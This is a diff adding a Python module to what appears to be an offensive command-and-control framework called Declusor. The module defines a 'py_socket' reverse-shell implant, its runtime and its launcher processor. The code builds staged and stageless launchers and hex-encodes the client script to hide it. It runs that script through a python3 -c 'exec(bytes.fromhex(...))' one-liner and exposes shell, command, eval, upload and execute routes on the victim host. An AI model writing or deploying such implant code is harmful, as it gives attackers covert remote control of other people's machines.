@@ -1,0 +1,275 @@
+"""Python client implant extension, runtime adapter, and asset processor."""
+
+from collections.abc import Mapping
+from pathlib import Path
+from typing import Final
+
+from declusor import config, contract, core, lang, util
+
+from .connection import PySocketConnection
+from .renderer import PySocketRenderer
+
+_DEFAULT_ROOT = Path(__file__).resolve().parents[2]
+
+
+class PySocketConfig(contract.ParsedArguments, total=False):
+    """Client-specific configuration options for py_socket."""
+
+
+class PySocketImplant(contract.IImplantExtension[PySocketConfig]):
+    """Implant that configures the Python reverse-shell client.
+
+    Registers the ``py_socket`` implant, which deploys a self-contained Python
+    agent compatible with any Python 3.6+ environment. Transport connectivity
+    is injected dynamically via the active ``ITransportRuntime`` connector.
+    """
+
+    name = "py_socket"
+    """Unique implant identifier."""
+
+    description = "Cross-platform Python reverse-shell implant with in-memory execution and subprocess fallback."
+    """Human-readable implant description."""
+
+    version = "1.0.0"
+    """SemVer version string."""
+
+    author = "Declusor Team"
+    """Author identifier."""
+
+    target_runtime = config.TargetRuntime.PYTHON.value
+    """Target runtime environment identifier for M x N transport composition."""
+
+    options_type = PySocketConfig
+    """Parsed options schema type."""
+
+    routes = {
+        config.OfficialRoute.LOAD.value: core.OFFICIAL_ROUTES[config.OfficialRoute.LOAD.value],
+        config.OfficialRoute.COMMAND.value: core.OFFICIAL_ROUTES[config.OfficialRoute.COMMAND.value],
+        config.OfficialRoute.EVAL.value: core.OFFICIAL_ROUTES[config.OfficialRoute.EVAL.value],
+        config.OfficialRoute.SHELL.value: core.OFFICIAL_ROUTES[config.OfficialRoute.SHELL.value],
+        config.OfficialRoute.UPLOAD.value: core.OFFICIAL_ROUTES[config.OfficialRoute.UPLOAD.value],
+        config.OfficialRoute.EXECUTE.value: core.OFFICIAL_ROUTES[config.OfficialRoute.EXECUTE.value],
+    }
+    """Supported route table mappings."""
+
+    supported_launcher_kinds: frozenset[config.LauncherKind] = frozenset(
+        {
+            config.LauncherKind.STAGED,
+            config.LauncherKind.STAGELESS,
+        }
+    )
+    """Set of supported launcher delivery kinds."""
+
+    @classmethod
+    def configure_parser(cls, parser: contract.IArgumentParser, /) -> None:
+        """Register py_socket-specific command-line arguments."""
+
+        return None
+
+    @classmethod
+    def extract_options(cls, raw: Mapping[str, object], /) -> PySocketConfig:
+        """Extract and construct typed options for py_socket."""
+
+        return PySocketConfig()
+
+    @classmethod
+    def build_config(
+        cls,
+        host: str,
+        port: int,
+        options: PySocketConfig,
+        /,
+        filesystem: contract.ImplantFilesystem | None = None,
+        mode: config.ExecutionMode = config.DEFAULT_EXECUTION_MODE,
+    ) -> contract.ImplantConfig[PySocketConfig]:
+        """Build the py_socket client configuration."""
+
+        resolved_filesystem = filesystem or contract.ImplantFilesystem.from_root(_DEFAULT_ROOT)
+
+        return contract.ImplantConfig(
+            kind=cls.name,
+            host=host,
+            port=port,
+            options=options,
+            options_type=cls.options_type,
+            filesystem=resolved_filesystem,
+            mode=mode,
+        )
+
+    @classmethod
+    def validate(cls, implant_config: contract.ImplantConfig[PySocketConfig], /) -> None:
+        """Validate the py_socket client configuration."""
+
+        core.validate_implant_launchers(
+            implant_config,
+            client_filename="py_socket_client.py",
+            stager_filename="py_socket_stager.py",
+        )
+
+    @classmethod
+    def build_runtime(
+        cls,
+        implant_config: contract.ImplantConfig[PySocketConfig],
+        /,
+        *,
+        client_connector: str = "",
+    ) -> contract.IImplantRuntime:
+        """Build the py_socket runtime from implant configuration and transport connector."""
+
+        return PySocketRuntime(implant_config, client_connector=client_connector)
+
+
+class PySocketRuntime(contract.IImplantRuntime):
+    """Runtime adapter between Python implant configuration and accepted transports."""
+
+    DEFAULT_WRAPPER_TEMPLATE: Final[str] = "python3 -c 'exec(bytes.fromhex(\"$DECLUSOR_SCRIPT\"))'"
+    """Default shell invocation template for monolithic stageless launcher."""
+
+    STAGED_WRAPPER_TEMPLATE: Final[str] = "python3 -c '$DECLUSOR_SCRIPT'"
+    """Shell invocation template for lightweight staged loader."""
+
+    def __init__(
+        self,
+        implant_config: contract.ImplantConfig[PySocketConfig],
+        /,
+        *,
+        client_connector: str = "",
+    ) -> None:
+        """Initialize Python implant runtime with active configuration, renderer, and processor."""
+
+        self._implant_config = implant_config
+        self._client_connector = client_connector
+        self._renderer = PySocketRenderer()
+        self._expected_ack = util.hash_sha256(config.DEFAULT_CLIENT_ACK_SEED)
+        self._processor = PySocketProcessor(implant_config.filesystem)
+
+    @property
+    def processor(self) -> contract.IImplantProcessor:
+        """The Python implant file store."""
+
+        return self._processor
+
+    @property
+    def launcher(self) -> contract.LauncherDelivery:
+        """Return the rendered Python client launcher delivery envelope."""
+
+        kind = self._implant_config.launcher_kind
+        rendered_bytes = self._processor.render_launcher(
+            self._implant_config.host,
+            self._implant_config.port,
+            acknowledge=self._expected_ack,
+            kind=kind,
+            client_connector=self._client_connector,
+        )
+
+        wrapper = self.STAGED_WRAPPER_TEMPLATE if kind is config.LauncherKind.STAGED else self.DEFAULT_WRAPPER_TEMPLATE
+
+        return contract.LauncherDelivery(
+            script=rendered_bytes,
+            wrapper_template=wrapper,
+            kind=kind,
+        )
+
+    def create_connection(self, transport: contract.ITransport, /) -> contract.IConnection:
+        """Create a py_socket connection for an accepted transport channel."""
+
+        stage1_payload: bytes | None = None
+        if self._implant_config.launcher_kind is config.LauncherKind.STAGED:
+            stageless_bytes = self._processor.render_launcher(
+                self._implant_config.host,
+                self._implant_config.port,
+                acknowledge=self._expected_ack,
+                kind=config.LauncherKind.STAGELESS,
+                client_connector="",
+            )
+            stage1_payload = core.decode_staged_payload(stageless_bytes)
+
+        return PySocketConnection(
+            transport,
+            self._renderer,
+            self._processor,
+            expected_ack=self._expected_ack,
+            timeout=self._implant_config.timeout or config.DEFAULT_CONNECTION_TIMEOUT,
+            stage1_payload=stage1_payload,
+        )
+
+
+class PySocketProcessor(core.AssetProcessor):
+    """Filesystem adapter for Python implant templates, libraries and payloads."""
+
+    def __init__(
+        self,
+        filesystem: contract.ImplantFilesystem,
+        library_extensions: tuple[str, ...] = (".py",),
+        module_extensions: tuple[str, ...] = (".py",),
+    ) -> None:
+        """Initialize asset processor with filesystem paths and permitted extensions."""
+
+        super().__init__(
+            filesystem,
+            library_extensions=library_extensions,
+            module_extensions=module_extensions,
+            library_separator=b"\n\n",
+        )
+
+    def render_launcher(
+        self,
+        host: str,
+        port: int,
+        /,
+        *,
+        acknowledge: bytes = b"",
+        kind: config.LauncherKind = config.LauncherKind.STAGELESS,
+        client_connector: str = "",
+    ) -> bytes:
+        """Read, interpolate, sanitize, and return client launcher script."""
+
+        connector_code = client_connector.strip() if client_connector else ""
+
+        if kind is config.LauncherKind.STAGED:
+            stager_path = self._filesystem.launchers / "py_socket_stager.py"
+
+            try:
+                stager_template = stager_path.read_text(encoding="utf-8")
+            except OSError as error:
+                raise config.ConnectionError(f"Failed to read stager script: {error}") from error
+
+            with_connector = stager_template.replace('"$DECLUSOR_TRANSPORT_CONNECTOR"', connector_code)
+            rendered = util.format_template(
+                with_connector,
+                HOST=host,
+                PORT=str(port),
+                DECLUSOR_HOST=host,
+                DECLUSOR_PORT=str(port),
+                DECLUSOR_MAX_TLV_FRAME_SIZE=str(config.MAX_TLV_FRAME_SIZE),
+            )
+
+            return rendered.strip().encode("utf-8")
+
+        launcher_path = self._filesystem.launchers / "py_socket_client.py"
+
+        try:
+            client_script_template = launcher_path.read_text(encoding="utf-8")
+        except OSError as error:
+            raise config.ConnectionError(f"Failed to read client script: {error}") from error
+
+        with_connector = client_script_template.replace('"$DECLUSOR_TRANSPORT_CONNECTOR"', connector_code)
+        hex_ack = acknowledge.hex()
+        rendered = util.format_template(
+            with_connector,
+            HOST=host,
+            PORT=str(port),
+            ACKNOWLEDGE=hex_ack,
+            DECLUSOR_HOST=host,
+            DECLUSOR_PORT=str(port),
+            DECLUSOR_ACK=hex_ack,
+            DECLUSOR_CH_EXIT=str(int(config.ChannelType.PROCESS_EXIT)),
+            DECLUSOR_CH_STDOUT=str(int(config.ChannelType.STDOUT)),
+            DECLUSOR_CH_HEARTBEAT=str(int(config.ChannelType.HEARTBEAT)),
+            DECLUSOR_MAX_TLV_FRAME_SIZE=str(config.MAX_TLV_FRAME_SIZE),
+        )
+
+        sanitized = lang.python.sanitize_source(rendered)
+        encoded = sanitized.encode("utf-8").hex()
+
+        return encoded.encode("ascii")
